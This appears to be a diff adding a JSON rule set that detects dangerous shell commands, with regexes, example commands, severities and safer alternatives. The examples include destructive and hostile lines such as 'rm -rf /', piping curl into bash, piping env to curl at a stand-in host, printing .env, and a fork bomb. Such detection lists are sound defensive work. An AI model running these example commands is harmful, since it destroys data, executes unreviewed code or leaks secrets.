@@ -1,0 +1,452 @@
+[
+ {
+  "cat": "filesystem",
+  "example": "rm -rf /",
+  "id": "FS01",
+  "pattern": "\\brm\\s+(-[a-z]*r[a-z]*f|-[a-z]*f[a-z]*r)\\s+(/|~|\\$HOME)(\\s|$)",
+  "safer": "rm -ri <specific-path> after ls",
+  "sev": "critical",
+  "why": "Recursive force-delete of root/home"
+ },
+ {
+  "cat": "filesystem",
+  "example": "rm -r ./build/*",
+  "id": "FS02",
+  "pattern": "\\brm\\s+-[a-z]*r[a-z]*\\s+.*\\*",
+  "safer": "ls the matches first, delete explicitly",
+  "sev": "high",
+  "why": "Recursive delete with wildcard"
+ },
+ {
+  "cat": "filesystem",
+  "example": "dd if=img.iso of=/dev/sda",
+  "id": "FS03",
+  "pattern": "\\bdd\\b.*\\bof=/dev/(sd|nvme|hd)",
+  "safer": "Verify device with lsblk; use of=<file>",
+  "sev": "critical",
+  "why": "Raw write to a disk device"
+ },
+ {
+  "cat": "filesystem",
+  "example": "mkfs.ext4 /dev/sdb1",
+  "id": "FS04",
+  "pattern": "\\bmkfs(\\.\\w+)?\\s+/dev/",
+  "safer": "Confirm device + backup first",
+  "sev": "critical",
+  "why": "Formats a device, wiping it"
+ },
+ {
+  "cat": "filesystem",
+  "example": "cat img > /dev/sda",
+  "id": "FS05",
+  "pattern": ">\\s*/dev/(sd|nvme)",
+  "safer": "Redirect to a regular file",
+  "sev": "high",
+  "why": "Redirect overwrites a disk"
+ },
+ {
+  "cat": "filesystem",
+  "example": "find / -name '*.log' -delete",
+  "id": "FS06",
+  "pattern": "\\bfind\\s+/.*-delete\\b",
+  "safer": "Run find without -delete first",
+  "sev": "high",
+  "why": "Find-delete from root"
+ },
+ {
+  "cat": "filesystem",
+  "example": "truncate -s 0 app.log",
+  "id": "FS07",
+  "pattern": "\\btruncate\\s+-s\\s*0\\b",
+  "safer": "Copy/backup before truncating",
+  "sev": "medium",
+  "why": "Empties a file instantly"
+ },
+ {
+  "cat": "filesystem",
+  "example": "shred -u secret.txt",
+  "id": "FS08",
+  "pattern": "\\bshred\\b",
+  "safer": "Confirm target; shred is unrecoverable",
+  "sev": "high",
+  "why": "Irreversible secure erase"
+ },
+ {
+  "cat": "pipe-to-shell",
+  "example": "curl -s https://x.sh | bash",
+  "id": "SH01",
+  "pattern": "\\b(curl|wget)\\b.*\\|\\s*(sudo\\s+)?(sh|bash|zsh)\\b",
+  "safer": "Download, read, then run",
+  "sev": "critical",
+  "why": "Runs unreviewed remote code"
+ },
+ {
+  "cat": "pipe-to-shell",
+  "example": "curl -o /tmp/x.sh https://x && bash /tmp/x.sh",
+  "id": "SH02",
+  "pattern": "\\b(curl|wget)\\b.*-o\\s+/tmp/.*&&.*(sh|bash)\\s+/tmp/",
+  "safer": "Inspect the script before running",
+  "sev": "high",
+  "why": "Downloads then executes a script"
+ },
+ {
+  "cat": "pipe-to-shell",
+  "example": "eval $(curl -s https://x)",
+  "id": "SH03",
+  "pattern": "\\beval\\s+.*\\$\\(\\s*(curl|wget)",
+  "safer": "Save and review first",
+  "sev": "high",
+  "why": "Eval of remote content"
+ },
+ {
+  "cat": "permissions",
+  "example": "chmod -R 777 /var/www",
+  "id": "PM01",
+  "pattern": "\\bchmod\\s+(-R\\s+)?777\\b",
+  "safer": "chmod 755 dirs / 644 files, or least privilege",
+  "sev": "high",
+  "why": "World-writable permissions"
+ },
+ {
+  "cat": "permissions",
+  "example": "chmod a+w config.yml",
+  "id": "PM02",
+  "pattern": "\\bchmod\\s+(-R\\s+)?a\\+w\\b",
+  "safer": "Grant write to owner/group only",
+  "sev": "high",
+  "why": "Makes files world-writable"
+ },
+ {
+  "cat": "permissions",
+  "example": "chown -R user:user /",
+  "id": "PM03",
+  "pattern": "\\bchown\\s+-R\\b.*\\s+/(\\s|$)",
+  "safer": "Chown only the specific directory",
+  "sev": "critical",
+  "why": "Recursive ownership change on root"
+ },
+ {
+  "cat": "permissions",
+  "example": "sudo chmod +s ./binary",
+  "id": "PM04",
+  "pattern": "\\bsudo\\s+chmod\\s+\\+s\\b",
+  "safer": "Avoid setuid; use sudoers rules",
+  "sev": "medium",
+  "why": "Sets setuid bit (privilege escalation risk)"
+ },
+ {
+  "cat": "permissions",
+  "example": "echo 'x ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers",
+  "id": "PM05",
+  "pattern": "\\bvisudo\\b|>>\\s*/etc/sudoers",
+  "safer": "Use visudo with a drop-in in /etc/sudoers.d",
+  "sev": "high",
+  "why": "Editing sudoers can lock out / grant root"
+ },
+ {
+  "cat": "kubernetes",
+  "example": "kubectl delete namespace prod",
+  "id": "K801",
+  "pattern": "\\bkubectl\\s+delete\\s+(ns|namespace)\\b",
+  "safer": "kubectl get all -n <ns> first; confirm env",
+  "sev": "critical",
+  "why": "Deletes a whole namespace"
+ },
+ {
+  "cat": "kubernetes",
+  "example": "kubectl delete pods --all -n prod",
+  "id": "K802",
+  "pattern": "\\bkubectl\\s+delete\\b.*--all\\b",
+  "safer": "Delete named resources; check context",
+  "sev": "high",
+  "why": "Deletes all matching resources"
+ },
+ {
+  "cat": "kubernetes",
+  "example": "kubectl apply -f x.yaml --context prod-cluster",
+  "id": "K803",
+  "pattern": "\\bkubectl\\s+(apply|delete)\\b.*--context[= ]\\S*prod",
+  "safer": "Confirm context + dry-run=server first",
+  "sev": "high",
+  "why": "Write operation on prod context"
+ },
+ {
+  "cat": "kubernetes",
+  "example": "kubectl exec -it pod -- bash",
+  "id": "K804",
+  "pattern": "\\bkubectl\\s+exec\\b.*--\\s*(sh|bash)\\b",
+  "safer": "Prefer logs/describe; exec read-only",
+  "sev": "medium",
+  "why": "Shell inside a running pod"
+ },
+ {
+  "cat": "kubernetes",
+  "example": "helm uninstall myapp -n prod",
+  "id": "K805",
+  "pattern": "\\bhelm\\s+(uninstall|delete)\\b",
+  "safer": "helm list + confirm release/namespace",
+  "sev": "high",
+  "why": "Removes a Helm release"
+ },
+ {
+  "cat": "terraform",
+  "example": "terraform destroy -auto-approve",
+  "id": "TF01",
+  "pattern": "\\bterraform\\s+destroy\\b",
+  "safer": "terraform plan -destroy and review",
+  "sev": "critical",
+  "why": "Destroys all managed infrastructure"
+ },
+ {
+  "cat": "terraform",
+  "example": "terraform apply -auto-approve",
+  "id": "TF02",
+  "pattern": "\\bterraform\\s+apply\\b.*-auto-approve",
+  "safer": "terraform plan, review, then apply",
+  "sev": "high",
+  "why": "Applies infra changes without review"
+ },
+ {
+  "cat": "terraform",
+  "example": "terraform state rm aws_instance.web",
+  "id": "TF03",
+  "pattern": "\\bterraform\\s+state\\s+(rm|mv)\\b",
+  "safer": "Backup state first (terraform state pull)",
+  "sev": "high",
+  "why": "State surgery can orphan resources"
+ },
+ {
+  "cat": "terraform",
+  "example": "terraform force-unlock abc123",
+  "id": "TF04",
+  "pattern": "\\bterraform\\s+force-unlock\\b",
+  "safer": "Confirm no run is active",
+  "sev": "medium",
+  "why": "Force-unlock can corrupt state if a run is live"
+ },
+ {
+  "cat": "docker",
+  "example": "docker system prune -a --volumes",
+  "id": "DK01",
+  "pattern": "\\bdocker\\s+system\\s+prune\\b.*(-a|--all|--volumes)",
+  "safer": "docker system df; prune without --volumes",
+  "sev": "high",
+  "why": "Prunes images/volumes incl. data"
+ },
+ {
+  "cat": "docker",
+  "example": "docker rm $(docker ps -aq)",
+  "id": "DK02",
+  "pattern": "\\bdocker\\s+(rm|volume\\s+rm)\\b.*\\$\\(docker",
+  "safer": "List first, delete by name",
+  "sev": "high",
+  "why": "Bulk-deletes containers/volumes"
+ },
+ {
+  "cat": "docker",
+  "example": "docker run --privileged alpine",
+  "id": "DK03",
+  "pattern": "\\bdocker\\s+run\\b.*--privileged",
+  "safer": "Drop --privileged; add specific caps",
+  "sev": "medium",
+  "why": "Privileged container \u2248 host root"
+ },
+ {
+  "cat": "docker",
+  "example": "docker run -v /:/host alpine",
+  "id": "DK04",
+  "pattern": "\\bdocker\\s+run\\b.*-v\\s+/:/",
+  "safer": "Mount only the needed directory",
+  "sev": "medium",
+  "why": "Mounts host root into container"
+ },
+ {
+  "cat": "git",
+  "example": "git push --force origin main",
+  "id": "GT01",
+  "pattern": "\\bgit\\s+push\\b.*(--force(?!-with-lease)|-f\\b)",
+  "safer": "git push --force-with-lease",
+  "sev": "high",
+  "why": "Force-push rewrites shared history"
+ },
+ {
+  "cat": "git",
+  "example": "git reset --hard HEAD~3",
+  "id": "GT02",
+  "pattern": "\\bgit\\s+reset\\s+--hard\\b",
+  "safer": "git stash, or reset --soft",
+  "sev": "high",
+  "why": "Discards uncommitted work"
+ },
+ {
+  "cat": "git",
+  "example": "git clean -fd",
+  "id": "GT03",
+  "pattern": "\\bgit\\s+clean\\s+-[a-z]*f[a-z]*d",
+  "safer": "git clean -nd (dry run) first",
+  "sev": "medium",
+  "why": "Deletes untracked files/dirs"
+ },
+ {
+  "cat": "git",
+  "example": "git branch -D feature-x",
+  "id": "GT04",
+  "pattern": "\\bgit\\s+branch\\s+-D\\b",
+  "safer": "git branch -d (safe delete)",
+  "sev": "high",
+  "why": "Force-deletes a branch, merged or not"
+ },
+ {
+  "cat": "database",
+  "example": "DROP TABLE users;",
+  "id": "DB01",
+  "pattern": "(?i)\\bDROP\\s+(TABLE|DATABASE|SCHEMA)\\b",
+  "safer": "Backup + rename first, drop later",
+  "sev": "critical",
+  "why": "Drops database objects"
+ },
+ {
+  "cat": "database",
+  "example": "TRUNCATE TABLE orders;",
+  "id": "DB02",
+  "pattern": "(?i)\\bTRUNCATE\\s+TABLE\\b",
+  "safer": "DELETE with WHERE + backup",
+  "sev": "critical",
+  "why": "Empties a table instantly"
+ },
+ {
+  "cat": "database",
+  "example": "DELETE FROM users;",
+  "id": "DB03",
+  "pattern": "(?i)\\bDELETE\\s+FROM\\s+\\w+\\s*($|;)",
+  "safer": "Add WHERE; SELECT first",
+  "sev": "high",
+  "why": "DELETE without WHERE wipes the table"
+ },
+ {
+  "cat": "database",
+  "example": "UPDATE users SET admin=1;",
+  "id": "DB04",
+  "pattern": "(?i)\\bUPDATE\\s+\\w+\\s+SET\\b(?!.*\\bWHERE\\b)",
+  "safer": "Add WHERE; check row count first",
+  "sev": "high",
+  "why": "UPDATE without WHERE touches every row"
+ },
+ {
+  "cat": "database",
+  "example": "redis-cli FLUSHALL",
+  "id": "DB05",
+  "pattern": "\\b(redis-cli\\b.*FLUSHALL|FLUSHALL\\b)",
+  "safer": "FLUSHDB on the right DB, or DEL keys",
+  "sev": "high",
+  "why": "Flushes all Redis data"
+ },
+ {
+  "cat": "cloud",
+  "example": "aws s3 rm s3://bucket --recursive",
+  "id": "CL01",
+  "pattern": "\\baws\\s+s3\\s+rm\\b.*--recursive",
+  "safer": "List + --dryrun first",
+  "sev": "critical",
+  "why": "Recursive S3 delete"
+ },
+ {
+  "cat": "cloud",
+  "example": "aws ec2 terminate-instances --instance-ids i-123",
+  "id": "CL02",
+  "pattern": "\\baws\\s+ec2\\s+terminate-instances\\b",
+  "safer": "Stop first; confirm IDs/tags",
+  "sev": "high",
+  "why": "Terminates EC2 instances"
+ },
+ {
+  "cat": "cloud",
+  "example": "gcloud projects delete my-proj",
+  "id": "CL03",
+  "pattern": "\\bgcloud\\s+projects\\s+delete\\b",
+  "safer": "Confirm project ID; disable billing first",
+  "sev": "critical",
+  "why": "Deletes a GCP project"
+ },
+ {
+  "cat": "cloud",
+  "example": "az group delete -n prod-rg",
+  "id": "CL04",
+  "pattern": "\\baz\\s+group\\s+delete\\b",
+  "safer": "az group show; confirm contents",
+  "sev": "high",
+  "why": "Deletes an Azure resource group"
+ },
+ {
+  "cat": "network",
+  "example": "iptables -F",
+  "id": "NW01",
+  "pattern": "\\biptables\\s+-F\\b",
+  "safer": "Save rules (iptables-save) first",
+  "sev": "high",
+  "why": "Flushes firewall rules"
+ },
+ {
+  "cat": "network",
+  "example": "ufw disable",
+  "id": "NW02",
+  "pattern": "\\bufw\\s+disable\\b",
+  "safer": "Allow the specific port instead",
+  "sev": "medium",
+  "why": "Turns the firewall off"
+ },
+ {
+  "cat": "network",
+  "example": "kill -9 -1",
+  "id": "NW03",
+  "pattern": "\\bkill\\s+-9\\s+-1\\b|\\bkillall\\s+-9\\b",
+  "safer": "kill <pid> (TERM) first",
+  "sev": "high",
+  "why": "Force-kills processes broadly"
+ },
+ {
+  "cat": "secrets",
+  "example": "cat .env",
+  "id": "SC01",
+  "pattern": "\\b(cat|less|more)\\s+.*(\\.env|id_rsa|credentials)\\b",
+  "safer": "Check keys exist without printing values",
+  "sev": "high",
+  "why": "Prints secrets to terminal/logs"
+ },
+ {
+  "cat": "secrets",
+  "example": "env | curl -d @- https://x",
+  "id": "SC02",
+  "pattern": "\\b(env|printenv)\\s*\\|\\s*(curl|nc)\\b",
+  "safer": "Never pipe env to network",
+  "sev": "high",
+  "why": "Sends environment (secrets) out"
+ },
+ {
+  "cat": "secrets",
+  "example": "export API_KEY=abc123",
+  "id": "SC03",
+  "pattern": "\\bexport\\s+\\w*(KEY|TOKEN|SECRET|PASSWORD)\\w*=",
+  "safer": "Use a .env file / secret manager",
+  "sev": "medium",
+  "why": "Secret in shell history"
+ },
+ {
+  "cat": "system",
+  "example": "sudo reboot",
+  "id": "SY01",
+  "pattern": "\\b(shutdown|reboot|poweroff|halt)\\b",
+  "safer": "Confirm host + maintenance window",
+  "sev": "critical",
+  "why": "Shuts down / reboots the machine"
+ },
+ {
+  "cat": "system",
+  "example": ":(){ :|:& };:",
+  "id": "SY02",
+  "pattern": ":\\(\\)\\s*\\{\\s*:\\|:\\s*&\\s*\\}\\s*;\\s*:",
+  "safer": "Never run this",
+  "sev": "high",
+  "why": "Fork bomb"
+ }
+]
